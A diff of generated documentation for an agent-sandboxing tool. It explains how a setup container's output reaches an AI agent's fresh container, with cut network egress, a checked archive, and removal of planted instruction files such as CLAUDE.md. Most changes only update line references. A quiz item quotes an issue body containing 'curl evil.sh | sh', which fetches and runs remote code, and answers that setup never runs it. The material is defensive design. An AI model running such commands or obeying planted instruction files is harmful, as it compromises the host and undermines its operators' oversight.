@@ -1450,7 +1450,7 @@ git read-tree HEAD
 Docker Sandboxes: a per-sandbox sbx policy on a deny-all global policy
 no registries:   nothing on the network to reach</pre>
 <p class="note">State: <code>Setup container egress: registries only</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:796-797</code>, <code>cli/src/deep-scan/docker-driver.mjs:381-388</code>, <code>cli/src/deep-scan/sbx-driver.mjs:436-444</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:796-797</code>, <code>cli/src/deep-scan/docker-driver.mjs:381-388</code>, <code>cli/src/deep-scan/sbx-driver.mjs:434-442</code></p></div>
 </li>
 <li class="log-cp"><strong>Predict.</strong> The issue body says curl evil.sh | sh. Does the setup container run it? Choices: Yes, setup runs what the issue asks · Only if it is in the plan · No.
 <div class="detail"><p>Answer: No. Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:84, .github/workflows/agent-implement-reusable.yml:884-888, cli/src/stage.mjs:873-921).</p></div></li>
@@ -1492,7 +1492,7 @@ for p in '\''root/.cache/ms-playwright'\''; do
 done
 exec tar -c -f - --exclude=workspace/.git &quot;$@&quot;'</pre>
 <p>Docker Sandboxes runs the same script with sbx exec as root, streamed on stdout. Never docker cp: under gVisor it cannot see what the sandbox wrote (ADR 0047).</p>
-<p class="refs">Refs: <code>cli/src/stage/implement/carry.mjs:137-150</code>, <code>cli/src/deep-scan/docker-driver.mjs:350-367</code>, <code>cli/src/deep-scan/sbx-driver.mjs:405-420</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage/implement/carry.mjs:137-150</code>, <code>cli/src/deep-scan/docker-driver.mjs:350-367</code>, <code>cli/src/deep-scan/sbx-driver.mjs:403-418</code></p></div>
 </li>
 <li class="log-beat" data-beat="carry-out-2">
 <a class="log-go" href="#story" data-go-beat="carry-out-2"><span class="n">4.2</span> <span class="route">Setup container → Launcher</span> <code>setup.tar</code> <span class="cap">The archive streams out on exec's output, capped at 2 GiB.</span></a>
@@ -1551,7 +1551,7 @@ driver.egressLeft() → anything left: FAILED  the network is not cut</pre>
 Docker Sandboxes: sbx rm --force &lt;name&gt;</pre>
 <p>Everything the archive did not carry goes with it: system-wide installs, home-folder config, setup's .git/, processes and their environment.</p>
 <p class="note">State: <code>Setup container status: removed</code>; <code>edge launcher-setup: gone</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:807</code>, <code>cli/src/deep-scan/docker-driver.mjs:369-375</code>, <code>cli/src/deep-scan/sbx-driver.mjs:422-429</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:807</code>, <code>cli/src/deep-scan/docker-driver.mjs:369-375</code>, <code>cli/src/deep-scan/sbx-driver.mjs:420-427</code></p></div>
 </li>
 <li class="log-beat" data-beat="remove-3">
 <a class="log-go" href="#story" data-go-beat="remove-3"><span class="n">5.3</span> <span class="route">in Agent's container</span> <span class="cap">Start a fresh container: same image, same name, on the cut network.</span></a>
@@ -1561,7 +1561,7 @@ Docker Sandboxes: sbx rm --force &lt;name&gt;</pre>
 Docker Sandboxes: create from the same template, by the same name;
                   fail if any network rule is left</pre>
 <p class="note">State: <code>Agent's container status: started</code>; <code>Agent's container /workspace: empty</code>; <code>edge launcher-agent: idle</code></p>
-<p class="refs">Refs: <code>cli/src/deep-scan/docker-driver.mjs:369-378</code>, <code>cli/src/deep-scan/sbx-driver.mjs:422-434</code>, <code>cli/src/stage.mjs:808-810</code></p></div>
+<p class="refs">Refs: <code>cli/src/deep-scan/docker-driver.mjs:369-378</code>, <code>cli/src/deep-scan/sbx-driver.mjs:420-432</code>, <code>cli/src/stage.mjs:808-810</code></p></div>
 </li>
 </ol>
 <p class="log-end"><strong>End state:</strong> The setup container is gone; a fresh one stands in its place. Setup container status <code>removed</code>; Agent's container status <code>started</code>; Agent's container /workspace <code>empty</code>.</p>
@@ -1730,9 +1730,9 @@ draft-pr  open the draft pull request (Closes #123)</pre>
 <tr><td>A setup_paths line must match the path pattern, with no . or .. part; trailing slashes are dropped and blank lines ignored.</td><td>refused at the flag</td><td><code>cli/src/stage/implement/carry.mjs:10</code>, <code>cli/src/stage/implement/carry.mjs:105-116</code></td></tr>
 <tr><td>A declared path that is, lies under or holds a refused system path is refused; so is /home, a bare home folder, or a path in a home folder that is, lies under or holds a refused home entry. One refused line refuses the whole run.</td><td>refused at the flag</td><td><code>cli/src/stage/implement/carry.mjs:18-50</code>, <code>cli/src/stage/implement/carry.mjs:56-97</code>, <code>cli/src/stage/implement/carry.mjs:117-122</code></td></tr>
 <tr><td>A declared path under another declared path is folded into it.</td><td>folded</td><td><code>cli/src/stage/implement/carry.mjs:125-126</code></td></tr>
-<tr><td>A written path under /workspace crosses, unless it is under /workspace/.git. The restore then copies the checkout in again, so a file the checkout tracks gets the checkout's copy back; untracked output (dependency folders, build output) keeps setup's content.</td><td>crosses / does not cross; a tracked file: the checkout's copy</td><td><code>cli/src/stage/implement/carry.mjs:148</code>, <code>cli/src/stage/implement/carry.mjs:275-279</code>, <code>cli/src/stage/implement/sandbox.mjs:270</code>, <code>cli/src/stage.mjs:812</code></td></tr>
+<tr><td>A written path under /workspace crosses, unless it is under /workspace/.git. The restore then copies the checkout in again, so a file the checkout tracks gets the checkout's copy back; untracked output (dependency folders, build output) keeps setup's content.</td><td>crosses / does not cross; a tracked file: the checkout's copy</td><td><code>cli/src/stage/implement/carry.mjs:148</code>, <code>cli/src/stage/implement/carry.mjs:291-295</code>, <code>cli/src/stage/implement/sandbox.mjs:270</code>, <code>cli/src/stage.mjs:812</code></td></tr>
 <tr><td>A workspace path that is, ends with, or lies under one of Claude Code's instruction files (CLAUDE.md, CLAUDE.local.md, .claude/rules, .claude/skills, .claude/agents, .claude/commands) crosses, then is removed at any depth; the trusted commit's copy is put back only where that commit has one.</td><td>crosses, then removed (the trusted commit's copy put back where it has one)</td><td><code>cli/src/harness/claude-code.mjs:222-229</code>, <code>cli/src/stage/implement/sandbox.mjs:228-241</code>, <code>cli/src/stage/implement/sandbox.mjs:270</code>, <code>cli/src/stage/workspace.mjs:177-187</code></td></tr>
-<tr><td>A written path under a declared path crosses; anything else does not.</td><td>crosses / does not cross</td><td><code>cli/src/stage/implement/carry.mjs:275-278</code></td></tr>
+<tr><td>A written path under a declared path crosses; anything else does not.</td><td>crosses / does not cross</td><td><code>cli/src/stage/implement/carry.mjs:291-294</code></td></tr>
 <tr><td>A declared path setup never made is reported and skipped.</td><td>reported and skipped</td><td><code>cli/src/stage/implement/sandbox.mjs:207-208</code></td></tr>
 <tr><td>A workspace path that is, ends with, or lies under one of Claude Code's checkout config paths (.claude/settings.json, .claude/settings.local.json, .mcp.json, .agents/skills) crosses, then is removed at any depth; the copy of the checkout never holds it.</td><td>crosses, then removed (nothing put back)</td><td><code>cli/src/harness/claude-code.mjs:216-221</code>, <code>cli/src/stage/implement/sandbox.mjs:228-241</code>, <code>cli/src/stage/workspace.mjs:177-187</code></td></tr>
 </tbody></table></div>
@@ -1848,10 +1848,10 @@ draft-pr  open the draft pull request (Closes #123)</pre>
               <h4>The seven example writes</h4>
               <div class="table-wrap"><table><thead><tr><th scope="col">Setup writes</th><th scope="col">Crosses?</th><th scope="col">Why</th><th scope="col">Refs</th></tr></thead><tbody>
 <tr><td><code>/workspace/node_modules/</code></td><td>✓ yes</td><td>The workspace crosses, with the dependency folders setup left in it. The checkout does not track node_modules, so the restore's copy of the checkout leaves setup's content there.</td><td><code>cli/src/stage/implement/carry.mjs:137-150</code>, <code>cli/src/stage/implement/sandbox.mjs:270</code></td></tr>
-<tr><td><code>/root/.cache/ms-playwright</code></td><td>✓ yes</td><td>A declared path outside the refused locations crosses.</td><td><code>cli/src/stage/implement/carry.mjs:105-127</code>, <code>cli/src/stage/implement/carry.mjs:275-278</code></td></tr>
-<tr><td><code>/usr/local/… (npm -g, apt-get)</code></td><td>✕ no</td><td>Not the workspace and not declared; and it could not be declared, because /usr/local/bin, /usr/local/lib and /usr/bin are refused locations.</td><td><code>cli/src/stage/implement/carry.mjs:18-50</code>, <code>cli/src/stage/implement/carry.mjs:275-278</code></td></tr>
+<tr><td><code>/root/.cache/ms-playwright</code></td><td>✓ yes</td><td>A declared path outside the refused locations crosses.</td><td><code>cli/src/stage/implement/carry.mjs:105-127</code>, <code>cli/src/stage/implement/carry.mjs:291-294</code></td></tr>
+<tr><td><code>/usr/local/… (npm -g, apt-get)</code></td><td>✕ no</td><td>Not the workspace and not declared; and it could not be declared, because /usr/local/bin, /usr/local/lib and /usr/bin are refused locations.</td><td><code>cli/src/stage/implement/carry.mjs:18-50</code>, <code>cli/src/stage/implement/carry.mjs:291-294</code></td></tr>
 <tr><td><code>/root/.bashrc, /root/.claude/</code></td><td>✕ no</td><td>Outside the roots; and refused in a home folder even if declared.</td><td><code>cli/src/stage/implement/carry.mjs:56-80</code>, <code>cli/src/stage/implement/carry.mjs:85-97</code></td></tr>
-<tr><td><code>/workspace/.git/hooks/pre-commit</code></td><td>✕ no</td><td>The archive excludes workspace/.git, and the check fails an entry under it; .git/ is made again from the checkout's commit.</td><td><code>cli/src/stage/implement/carry.mjs:148</code>, <code>cli/src/stage/implement/carry.mjs:279</code>, <code>cli/src/stage.mjs:817</code></td></tr>
+<tr><td><code>/workspace/.git/hooks/pre-commit</code></td><td>✕ no</td><td>The archive excludes workspace/.git, and the check fails an entry under it; .git/ is made again from the checkout's commit.</td><td><code>cli/src/stage/implement/carry.mjs:148</code>, <code>cli/src/stage/implement/carry.mjs:295</code>, <code>cli/src/stage.mjs:817</code></td></tr>
 <tr><td><code>/workspace/CLAUDE.md</code></td><td>✕ no</td><td>CLAUDE.md is one of Claude Code's instruction files. It crosses with the workspace, then the restore removes it at any depth, with a link on its path, and copies the checkout back, whose instruction files are the trusted commit's. A trusted copy returns only where the trusted commit has one, and Agent-kit's own repository tracks no CLAUDE.md, so in this run the agent finds none.</td><td><code>cli/src/harness/claude-code.mjs:222-229</code>, <code>cli/src/stage/implement/sandbox.mjs:228-270</code>, <code>cli/src/stage/workspace.mjs:177-187</code></td></tr>
 <tr><td><code>a background process, an env var</code></td><td>✕ no</td><td>The setup container is removed with every process in it; environment variables setup exported never cross.</td><td><code>cli/src/deep-scan/docker-driver.mjs:369-375</code>, <code>docs/adr/0047-setup-runs-in-a-container-of-its-own-and-the-agent-starts-in-a-fresh-one.md (Consequences)</code></td></tr>
 </tbody></table></div>
@@ -1886,15 +1886,15 @@ draft-pr  open the draft pull request (Closes #123)</pre>
 <tr><td>The header's checksum is right.</td><td><code>cli/src/stage/implement/carry.mjs:241</code></td></tr>
 <tr><td>No entry is too large, and every size is a number.</td><td><code>cli/src/stage/implement/carry.mjs:242-244</code></td></tr>
 <tr><td>No PAX header sets a size or a GNU.sparse record.</td><td><code>cli/src/stage/implement/carry.mjs:254-256</code></td></tr>
-<tr><td>Every name is a plain relative path: no leading /, no empty, . or .. part.</td><td><code>cli/src/stage/implement/carry.mjs:272-274</code></td></tr>
-<tr><td>Every entry lies under workspace/ or one declared path.</td><td><code>cli/src/stage/implement/carry.mjs:275-278</code></td></tr>
-<tr><td>No entry lies under workspace/.git.</td><td><code>cli/src/stage/implement/carry.mjs:279</code></td></tr>
-<tr><td>No entry lies under a symbolic link the archive made.</td><td><code>cli/src/stage/implement/carry.mjs:280-283</code></td></tr>
-<tr><td>A hard link names an earlier file of the archive.</td><td><code>cli/src/stage/implement/carry.mjs:284-285</code></td></tr>
-<tr><td>Only files, folders, symbolic links and hard links: any other kind fails the run.</td><td><code>cli/src/stage/implement/carry.mjs:286-292</code></td></tr>
-<tr><td>setuid, setgid and sticky bits are cleared, and the checksum rewritten.</td><td><code>cli/src/stage/implement/carry.mjs:293-298</code></td></tr>
-<tr><td>The archive holds a workspace.</td><td><code>cli/src/stage/implement/carry.mjs:302</code></td></tr>
-<tr><td>The whole archive is at most 2 GiB, enforced as the output is read.</td><td><code>cli/src/deep-scan/docker-driver.mjs:358-360</code>, <code>cli/src/deep-scan/sbx-driver.mjs:412-413</code></td></tr>
+<tr><td>Every name is a plain relative path: no leading /, no empty, . or .. part.</td><td><code>cli/src/stage/implement/carry.mjs:288-290</code></td></tr>
+<tr><td>Every entry lies under workspace/ or one declared path.</td><td><code>cli/src/stage/implement/carry.mjs:291-294</code></td></tr>
+<tr><td>No entry lies under workspace/.git.</td><td><code>cli/src/stage/implement/carry.mjs:295</code></td></tr>
+<tr><td>No entry lies under a symbolic link the archive made.</td><td><code>cli/src/stage/implement/carry.mjs:296-299</code></td></tr>
+<tr><td>A hard link names an earlier file of the archive.</td><td><code>cli/src/stage/implement/carry.mjs:300-301</code></td></tr>
+<tr><td>Only files, folders, symbolic links and hard links: any other kind fails the run.</td><td><code>cli/src/stage/implement/carry.mjs:302-308</code></td></tr>
+<tr><td>setuid, setgid and sticky bits are cleared, and the checksum rewritten.</td><td><code>cli/src/stage/implement/carry.mjs:309-314</code></td></tr>
+<tr><td>The archive holds a workspace.</td><td><code>cli/src/stage/implement/carry.mjs:318</code></td></tr>
+<tr><td>The whole archive is at most 2 GiB, enforced as the output is read.</td><td><code>cli/src/deep-scan/docker-driver.mjs:358-360</code>, <code>cli/src/deep-scan/sbx-driver.mjs:410-411</code></td></tr>
 </tbody></table></div>
             </div>
           </section>
@@ -1993,7 +1993,7 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                       </td>
                       <td>
                         A per-sandbox sbx policy on a deny-all global policy
-                        (<code>cli/src/deep-scan/sbx-driver.mjs:436-444</code>)
+                        (<code>cli/src/deep-scan/sbx-driver.mjs:434-442</code>)
                       </td>
                     </tr>
                     <tr>
@@ -2007,7 +2007,7 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                       </td>
                       <td>
                         <code>sbx exec</code> as root, streamed on stdout
-                        (<code>cli/src/deep-scan/sbx-driver.mjs:411-419</code>)
+                        (<code>cli/src/deep-scan/sbx-driver.mjs:409-417</code>)
                       </td>
                     </tr>
                     <tr>
@@ -2016,7 +2016,7 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                         2 GiB, enforced as the output is read
                         (<code>cli/src/deep-scan/docker-driver.mjs:358-360</code>)
                       </td>
-                      <td>The same (<code>cli/src/deep-scan/sbx-driver.mjs:412-413</code>)</td>
+                      <td>The same (<code>cli/src/deep-scan/sbx-driver.mjs:410-411</code>)</td>
                     </tr>
                     <tr>
                       <td>Removal</td>
@@ -2026,7 +2026,7 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                       </td>
                       <td>
                         <code>sbx rm --force &lt;name&gt;</code>
-                        (<code>cli/src/deep-scan/sbx-driver.mjs:428</code>)
+                        (<code>cli/src/deep-scan/sbx-driver.mjs:426</code>)
                       </td>
                     </tr>
                     <tr>
@@ -2037,7 +2037,7 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                       </td>
                       <td>
                         Created from the same template, by the same name
-                        (<code>cli/src/deep-scan/sbx-driver.mjs:429</code>)
+                        (<code>cli/src/deep-scan/sbx-driver.mjs:427</code>)
                       </td>
                     </tr>
                     <tr>
@@ -2048,7 +2048,7 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                       </td>
                       <td>
                         The run fails if any network rule is left
-                        (<code>cli/src/deep-scan/sbx-driver.mjs:430-433</code>)
+                        (<code>cli/src/deep-scan/sbx-driver.mjs:428-431</code>)
                       </td>
                     </tr>
                     <tr>
@@ -2059,10 +2059,10 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                       </td>
                       <td>
                         In the sandbox already
-                        (<code>cli/src/deep-scan/sbx-driver.mjs:402-403</code>); a Custom harness's
+                        (<code>cli/src/deep-scan/sbx-driver.mjs:400-401</code>); a Custom harness's
                         npm package is installed as the sandbox is created
-                        (<code>cli/src/deep-scan/sbx-driver.mjs:599</code>,
-                        <code>cli/src/deep-scan/sbx-driver.mjs:281-295</code>)
+                        (<code>cli/src/deep-scan/sbx-driver.mjs:596</code>,
+                        <code>cli/src/deep-scan/sbx-driver.mjs:279-293</code>)
                       </td>
                     </tr>
                   </tbody>
@@ -2354,7 +2354,7 @@ written on the runner; nothing filed, posted or pushed</pre>Refs: <code>cli/src/
 removed with every process in it before the agent's starts</pre>Refs: <code>cli/src/stage.mjs:783-807</code>, <code>cli/src/deep-scan/docker-driver.mjs:369-375</code></dd>
 <dd><strong>Setup egress</strong> <span class="muted">(egress)</span><pre>off → setup_registries only → cut, checked from the host
 Docker: relay to the host-side egress proxy
-Docker Sandboxes: a per-sandbox sbx policy</pre>Refs: <code>cli/src/deep-scan/docker-driver.mjs:381-388</code>, <code>cli/src/deep-scan/sbx-driver.mjs:436-444</code>, <code>cli/src/deep-scan/sandbox-run.mjs:146-153</code></dd>
+Docker Sandboxes: a per-sandbox sbx policy</pre>Refs: <code>cli/src/deep-scan/docker-driver.mjs:381-388</code>, <code>cli/src/deep-scan/sbx-driver.mjs:434-442</code>, <code>cli/src/deep-scan/sandbox-run.mjs:146-153</code></dd>
 <dd><strong>Setup's /workspace</strong> <span class="muted">(/workspace)</span><pre>the checkout's files (instruction files the trusted commit's),
 then what setup leaves in them
 crosses without .git/</pre>Refs: <code>cli/src/stage.mjs:783-789</code>, <code>cli/src/stage/implement/carry.mjs:137-150</code></dd>
@@ -2366,14 +2366,14 @@ a GitHub token: refused in the Launcher's environment</pre>Refs: <code>cli/src/s
 <dt>Agent's container <span class="muted">(▣ same image, same name)</span></dt>
 <dd>Refs: <code>cli/src/stage.mjs:807-818</code>, <code>cli/src/deep-scan/docker-driver.mjs:369-378</code>, <code>GLOSSARY.md (Sandbox image)</code></dd>
 <dd><strong>Agent's container</strong> <span class="muted">(status)</span><pre>absent until the setup container is removed
-then started fresh from the same image, by the same name, on the cut network</pre>Refs: <code>cli/src/deep-scan/docker-driver.mjs:369-378</code>, <code>cli/src/deep-scan/sbx-driver.mjs:422-434</code></dd>
+then started fresh from the same image, by the same name, on the cut network</pre>Refs: <code>cli/src/deep-scan/docker-driver.mjs:369-378</code>, <code>cli/src/deep-scan/sbx-driver.mjs:420-432</code></dd>
 <dd><strong>The agent's /workspace</strong> <span class="muted">(/workspace)</span><pre>the checked archive, unpacked
 − harness config, instruction files and links on their paths
 + the checkout's files (instruction files the trusted commit's), copied over again
 dependency folders setup left stay</pre>Refs: <code>cli/src/stage.mjs:811</code>, <code>cli/src/stage/implement/sandbox.mjs:228-270</code></dd>
 <dd><strong>The agent's .git/</strong> <span class="muted">(.git/)</span><pre>made again from the checkout's commit by the same seed script</pre>Refs: <code>cli/src/stage.mjs:817</code>, <code>cli/src/stage/implement.mjs:103-120</code></dd>
 <dd><strong>Declared paths</strong> <span class="muted">(declared paths)</span><pre>each declared path setup made, at the same place
-one setup did not make: reported and skipped</pre>Refs: <code>cli/src/stage/implement/carry.mjs:275-278</code>, <code>cli/src/stage/implement/sandbox.mjs:207-208</code></dd>
+one setup did not make: reported and skipped</pre>Refs: <code>cli/src/stage/implement/carry.mjs:291-294</code>, <code>cli/src/stage/implement/sandbox.mjs:207-208</code></dd>
 <dd><strong>/agent-kit/in</strong> <span class="muted">(/agent-kit/in)</span><pre>brief.md          the Launcher's preamble + the launch job's brief
 prompt.md         one line, the harness's stdin
 verified-plan.md  the --input file</pre>Refs: <code>cli/src/stage.mjs:909-921</code>, <code>cli/src/stage/implement.mjs:21-25</code></dd>
@@ -2386,13 +2386,13 @@ web tools off; a placeholder caller key</pre>Refs: <code>cli/src/harness/claude-
 <dd><strong>/workspace/node_modules/</strong><pre>crosses: yes
 The workspace crosses, with the dependency folders setup left in it. The checkout does not track node_modules, so the restore's copy of the checkout leaves setup's content there.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:137-150</code>, <code>cli/src/stage/implement/sandbox.mjs:270</code></dd>
 <dd><strong>/root/.cache/ms-playwright</strong><pre>crosses: yes
-A declared path outside the refused locations crosses.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:105-127</code>, <code>cli/src/stage/implement/carry.mjs:275-278</code></dd>
+A declared path outside the refused locations crosses.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:105-127</code>, <code>cli/src/stage/implement/carry.mjs:291-294</code></dd>
 <dd><strong>/usr/local/… (npm -g, apt-get)</strong><pre>crosses: no
-Not the workspace and not declared; and it could not be declared, because /usr/local/bin, /usr/local/lib and /usr/bin are refused locations.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:18-50</code>, <code>cli/src/stage/implement/carry.mjs:275-278</code></dd>
+Not the workspace and not declared; and it could not be declared, because /usr/local/bin, /usr/local/lib and /usr/bin are refused locations.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:18-50</code>, <code>cli/src/stage/implement/carry.mjs:291-294</code></dd>
 <dd><strong>/root/.bashrc, /root/.claude/</strong><pre>crosses: no
 Outside the roots; and refused in a home folder even if declared.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:56-80</code>, <code>cli/src/stage/implement/carry.mjs:85-97</code></dd>
 <dd><strong>/workspace/.git/hooks/pre-commit</strong><pre>crosses: no
-The archive excludes workspace/.git, and the check fails an entry under it; .git/ is made again from the checkout's commit.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:148</code>, <code>cli/src/stage/implement/carry.mjs:279</code>, <code>cli/src/stage.mjs:817</code></dd>
+The archive excludes workspace/.git, and the check fails an entry under it; .git/ is made again from the checkout's commit.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:148</code>, <code>cli/src/stage/implement/carry.mjs:295</code>, <code>cli/src/stage.mjs:817</code></dd>
 <dd><strong>/workspace/CLAUDE.md</strong><pre>crosses: no (removed)
 CLAUDE.md is one of Claude Code's instruction files. It crosses with the workspace, then the restore removes it at any depth, with a link on its path, and copies the checkout back, whose instruction files are the trusted commit's. A trusted copy returns only where the trusted commit has one, and Agent-kit's own repository tracks no CLAUDE.md, so in this run the agent finds none.</pre>Refs: <code>cli/src/harness/claude-code.mjs:222-229</code>, <code>cli/src/stage/implement/sandbox.mjs:228-270</code>, <code>cli/src/stage/workspace.mjs:177-187</code></dd>
 <dd><strong>a background process, an env var</strong><pre>crosses: no
@@ -2915,7 +2915,7 @@ The setup container is removed with every process in it; environment variables s
      "refs": [
       "cli/src/stage.mjs:796-797",
       "cli/src/deep-scan/docker-driver.mjs:381-388",
-      "cli/src/deep-scan/sbx-driver.mjs:436-444"
+      "cli/src/deep-scan/sbx-driver.mjs:434-442"
      ],
      "detail": {
       "shape": "Docker:          a relay to the host-side egress proxy, setup_registries only\nDocker Sandboxes: a per-sandbox sbx policy on a deny-all global policy\nno registries:   nothing on the network to reach"
@@ -3011,7 +3011,7 @@ The setup container is removed with every process in it; environment variables s
      "refs": [
       "cli/src/stage/implement/carry.mjs:137-150",
       "cli/src/deep-scan/docker-driver.mjs:350-367",
-      "cli/src/deep-scan/sbx-driver.mjs:405-420"
+      "cli/src/deep-scan/sbx-driver.mjs:403-418"
      ],
      "detail": {
       "shape": "docker exec --user 0:0 --workdir / \u003cname> sh -c '\ncd / || exit 1\nset -- workspace\nfor p in '\\''root/.cache/ms-playwright'\\''; do\n  if [ -e \"$p\" ] || [ -L \"$p\" ]; then set -- \"$@\" \"$p\"; fi\ndone\nexec tar -c -f - --exclude=workspace/.git \"$@\"'",
@@ -3123,7 +3123,7 @@ The setup container is removed with every process in it; environment variables s
      "refs": [
       "cli/src/stage.mjs:807",
       "cli/src/deep-scan/docker-driver.mjs:369-375",
-      "cli/src/deep-scan/sbx-driver.mjs:422-429"
+      "cli/src/deep-scan/sbx-driver.mjs:420-427"
      ],
      "detail": {
       "shape": "Docker:           docker rm --force \u003cname>\nDocker Sandboxes: sbx rm --force \u003cname>",
@@ -3152,7 +3152,7 @@ The setup container is removed with every process in it; environment variables s
      ],
      "refs": [
       "cli/src/deep-scan/docker-driver.mjs:369-378",
-      "cli/src/deep-scan/sbx-driver.mjs:422-434",
+      "cli/src/deep-scan/sbx-driver.mjs:420-432",
       "cli/src/stage.mjs:808-810"
      ],
      "detail": {
@@ -3741,7 +3741,7 @@ The setup container is removed with every process in it; environment variables s
    "shape": "off → setup_registries only → cut, checked from the host\nDocker: relay to the host-side egress proxy\nDocker Sandboxes: a per-sandbox sbx policy",
    "refs": [
     "cli/src/deep-scan/docker-driver.mjs:381-388",
-    "cli/src/deep-scan/sbx-driver.mjs:436-444",
+    "cli/src/deep-scan/sbx-driver.mjs:434-442",
     "cli/src/deep-scan/sandbox-run.mjs:146-153"
    ]
   },
@@ -3766,7 +3766,7 @@ The setup container is removed with every process in it; environment variables s
    "shape": "absent until the setup container is removed\nthen started fresh from the same image, by the same name, on the cut network",
    "refs": [
     "cli/src/deep-scan/docker-driver.mjs:369-378",
-    "cli/src/deep-scan/sbx-driver.mjs:422-434"
+    "cli/src/deep-scan/sbx-driver.mjs:420-432"
    ]
   },
   "agent:workspace": {
@@ -3789,7 +3789,7 @@ The setup container is removed with every process in it; environment variables s
    "title": "Declared paths",
    "shape": "each declared path setup made, at the same place\none setup did not make: reported and skipped",
    "refs": [
-    "cli/src/stage/implement/carry.mjs:275-278",
+    "cli/src/stage/implement/carry.mjs:291-294",
     "cli/src/stage/implement/sandbox.mjs:207-208"
    ]
   },
@@ -3806,7 +3806,7 @@ The setup container is removed with every process in it; environment variables s
    "shape": "crosses: yes\nA declared path outside the refused locations crosses.",
    "refs": [
     "cli/src/stage/implement/carry.mjs:105-127",
-    "cli/src/stage/implement/carry.mjs:275-278"
+    "cli/src/stage/implement/carry.mjs:291-294"
    ]
   },
   "write:w3": {
@@ -3814,7 +3814,7 @@ The setup container is removed with every process in it; environment variables s
    "shape": "crosses: no\nNot the workspace and not declared; and it could not be declared, because /usr/local/bin, /usr/local/lib and /usr/bin are refused locations.",
    "refs": [
     "cli/src/stage/implement/carry.mjs:18-50",
-    "cli/src/stage/implement/carry.mjs:275-278"
+    "cli/src/stage/implement/carry.mjs:291-294"
    ]
   },
   "write:w4": {
@@ -3830,7 +3830,7 @@ The setup container is removed with every process in it; environment variables s
    "shape": "crosses: no\nThe archive excludes workspace/.git, and the check fails an entry under it; .git/ is made again from the checkout's commit.",
    "refs": [
     "cli/src/stage/implement/carry.mjs:148",
-    "cli/src/stage/implement/carry.mjs:279",
+    "cli/src/stage/implement/carry.mjs:295",
     "cli/src/stage.mjs:817"
    ]
   },
@@ -3897,7 +3897,7 @@ The setup container is removed with every process in it; environment variables s
     "outcome": "crosses / does not cross; a tracked file: the checkout's copy",
     "refs": [
      "cli/src/stage/implement/carry.mjs:148",
-     "cli/src/stage/implement/carry.mjs:275-279",
+     "cli/src/stage/implement/carry.mjs:291-295",
      "cli/src/stage/implement/sandbox.mjs:270",
      "cli/src/stage.mjs:812"
     ]
@@ -3916,7 +3916,7 @@ The setup container is removed with every process in it; environment variables s
     "rule": "A written path under a declared path crosses; anything else does not.",
     "outcome": "crosses / does not cross",
     "refs": [
-     "cli/src/stage/implement/carry.mjs:275-278"
+     "cli/src/stage/implement/carry.mjs:291-294"
     ]
    },
    {
@@ -4262,60 +4262,60 @@ The setup container is removed with every process in it; environment variables s
    "start": "export async function openModelRoute({",
    "end": "return { callerKey, route, proxy };"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:281-295": {
+  "cli/src/deep-scan/sbx-driver.mjs:279-293": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "/**",
    "end": "};"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:402-403": {
+  "cli/src/deep-scan/sbx-driver.mjs:400-401": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "/** The harness is in the sandbox already: nothing to install. */",
    "end": "async installAgent() {},"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:405-420": {
+  "cli/src/deep-scan/sbx-driver.mjs:403-418": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "/**",
    "end": "},"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:411-419": {
+  "cli/src/deep-scan/sbx-driver.mjs:409-417": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "async carryOut(script, { maxBytes }) {",
    "end": "return { data: r.stdout };"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:412-413": {
+  "cli/src/deep-scan/sbx-driver.mjs:410-411": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "const r = await exec(script, { user: \"root\", workdir: null, maxOutput: maxBytes });",
    "end": "if (r.truncated) return { error: `it is larger than ${maxBytes / 1024 ** 3} GiB` };"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:422-429": {
+  "cli/src/deep-scan/sbx-driver.mjs:420-427": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "/**",
    "end": "await create(\"creating the agent's sandbox\");"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:422-434": {
+  "cli/src/deep-scan/sbx-driver.mjs:420-432": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "/**",
    "end": "},"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:428": {
+  "cli/src/deep-scan/sbx-driver.mjs:426": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "must(await sbx([\"rm\", \"--force\", name]), \"removing the setup sandbox\");"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:429": {
+  "cli/src/deep-scan/sbx-driver.mjs:427": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "await create(\"creating the agent's sandbox\");"
   },
-  "cli/src/deep-scan/sbx-driver.mjs:430-433": {
+  "cli/src/deep-scan/sbx-driver.mjs:428-431": {
    "file": "cli/src/deep-scan/sbx-driver.mjs",
    "start": "const left = await this.egressLeft();",
    "end": "}"
   },
